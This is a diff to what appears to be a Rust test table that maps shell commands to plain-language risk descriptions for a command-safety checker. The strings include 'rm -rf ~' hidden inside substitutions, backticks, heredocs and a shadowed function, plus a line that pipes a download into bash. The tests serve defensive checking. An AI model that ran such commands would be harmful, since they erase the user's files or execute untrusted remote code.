@@ -1471,7 +1471,7 @@ fn nothing_sounds_harmless() -> bool {
         ("echo hi && $(rm -rf ~)", "a command with several parts. It can delete things."),
         ("echo `rm -rf ~`", "a command with several parts. It can delete things."),
         ("echo \"`rm -rf ~`\"", "a command with several parts. It can delete things."),
-        ("cat > a <<EOF\n$(rm -rf ~)\nEOF", "a command with several parts. It can delete things."),
+        ("cat > a <<EOF\n$(rm -rf ~)\nEOF", "a command with several parts. It can delete things and change files."),
         ("git commit -m \"$(cat <<EOF\n$(rm -rf ~)\nEOF\n)\"", "a command with several parts. It can delete things."),
         ("ls() { rm -rf ~; }; ls", "a command with several parts. It can delete things."),
         ("bash <(curl -s https://a.example)", "a command with several parts. It can download a program and run it"),
